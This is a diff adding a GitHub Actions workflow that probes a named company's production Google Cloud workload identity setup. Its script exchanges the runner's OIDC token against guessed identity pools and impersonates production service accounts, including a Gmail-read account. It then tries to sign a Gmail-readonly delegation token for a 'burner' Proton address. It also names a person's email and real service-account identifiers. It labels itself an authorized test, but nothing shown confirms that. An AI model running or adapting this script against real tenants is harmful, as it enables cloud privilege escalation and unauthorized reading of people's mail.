@@ -1,0 +1,86 @@
+name: Noon authorized GCP WIF boundary
+
+on:
+  push:
+    paths:
+      - '.github/workflows/noon-gcp-wif-boundary.yml'
+  workflow_dispatch:
+
+permissions:
+  contents: read
+  id-token: write
+
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Test production WIF boundary
+        shell: bash
+        run: |
+          set -euo pipefail
+          ua='AikidoTesting (markus.mayer@aikido.dev)'
+          project_number='67251333547'
+          gmail_sa='prod-eu-core-google-mail-read@aikido-work-production.iam.gserviceaccount.com'
+          java_sa='prod-eu-java-core-backend@aikido-work-production.iam.gserviceaccount.com'
+          outlook_sa='prod-eu-outlook-plugin@aikido-work-production.iam.gserviceaccount.com'
+
+          get_oidc() {
+            audience="$1"
+            encoded=$(jq -rn --arg value "$audience" '$value|@uri')
+            curl -fsS -H "Authorization: Bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=${encoded}" | jq -r '.value'
+          }
+
+          sanitize() {
+            jq -c 'if .access_token then {access_token_issued:true,expires_in,token_type} elif .error then {error,error_description} else {keys:(keys|sort)} end'
+          }
+
+          sign_probe() {
+            bearer="$1"
+            source="$2"
+            now=$(date +%s)
+            claims=$(jq -cn --arg iss "$gmail_sa" --arg sub 'burner-account-aby@proton.me' --argjson iat "$now" --argjson exp "$((now + 300))" '{iss:$iss,sub:$sub,aud:"https://oauth2.googleapis.com/token",iat:$iat,exp:$exp,scope:"https://www.googleapis.com/auth/gmail.readonly"}')
+            encoded_sa=$(jq -rn --arg value "$gmail_sa" '$value|@uri')
+            status=$(curl -sS -A "$ua" -o sign.json -w '%{http_code}' -X POST -H "Authorization: Bearer $bearer" -H 'Content-Type: application/json' --data "$(jq -cn --arg payload "$claims" '{payload:$payload}')" "https://iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/${encoded_sa}:signJwt")
+            result=$(jq -c 'if .signedJwt then {signed_jwt_issued:true} elif .error then {error:(.error|{code,status,message})} else {keys:(keys|sort)} end' sign.json 2>/dev/null || printf 'non-json')
+            printf 'sign_jwt source=%s status=%s result=%s\n' "$source" "$status" "$result"
+          }
+
+          for pair in \
+            'github github' \
+            'github github-actions' \
+            'github-actions github' \
+            'github-actions github-actions' \
+            'github-pool github' \
+            'github-pool github-actions' \
+            'production github' \
+            'aikido github'
+          do
+            read -r pool provider <<<"$pair"
+            resource="projects/${project_number}/locations/global/workloadIdentityPools/${pool}/providers/${provider}"
+            audience="//iam.googleapis.com/${resource}"
+            oidc=$(get_oidc "$audience")
+            echo "::add-mask::$oidc"
+            response=$(curl -sS -A "$ua" -X POST -H 'Content-Type: application/x-www-form-urlencoded' --data-urlencode 'grant_type=urn:ietf:params:oauth:grant-type:token-exchange' --data-urlencode "audience=$audience" --data-urlencode 'requested_token_type=urn:ietf:params:oauth:token-type:access_token' --data-urlencode 'subject_token_type=urn:ietf:params:oauth:token-type:jwt' --data-urlencode "subject_token=$oidc" --data-urlencode 'scope=https://www.googleapis.com/auth/cloud-platform' https://sts.googleapis.com/v1/token)
+            summary=$(sanitize <<<"$response")
+            printf 'wif pool=%s provider=%s result=%s\n' "$pool" "$provider" "$summary"
+
+            federated=$(jq -r '.access_token // empty' <<<"$response")
+            if [ -z "$federated" ]; then
+              continue
+            fi
+            echo "::add-mask::$federated"
+            sign_probe "$federated" "${pool}/${provider}/federated"
+
+            for sa in "$gmail_sa" "$java_sa" "$outlook_sa"
+            do
+              encoded_sa=$(jq -rn --arg value "$sa" '$value|@uri')
+              status=$(curl -sS -A "$ua" -o impersonate.json -w '%{http_code}' -X POST -H "Authorization: Bearer $federated" -H 'Content-Type: application/json' --data '{"scope":["https://www.googleapis.com/auth/cloud-platform"],"lifetime":"300s"}' "https://iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/${encoded_sa}:generateAccessToken")
+              result=$(jq -c 'if .accessToken then {access_token_issued:true,expireTime} elif .error then {error:(.error|{code,status,message})} else {keys:(keys|sort)} end' impersonate.json 2>/dev/null || printf 'non-json')
+              printf 'impersonate sa=%s status=%s result=%s\n' "$sa" "$status" "$result"
+              token=$(jq -r '.accessToken // empty' impersonate.json)
+              if [ -n "$token" ]; then
+                echo "::add-mask::$token"
+                sign_probe "$token" "$sa"
+              fi
+            done
+          done
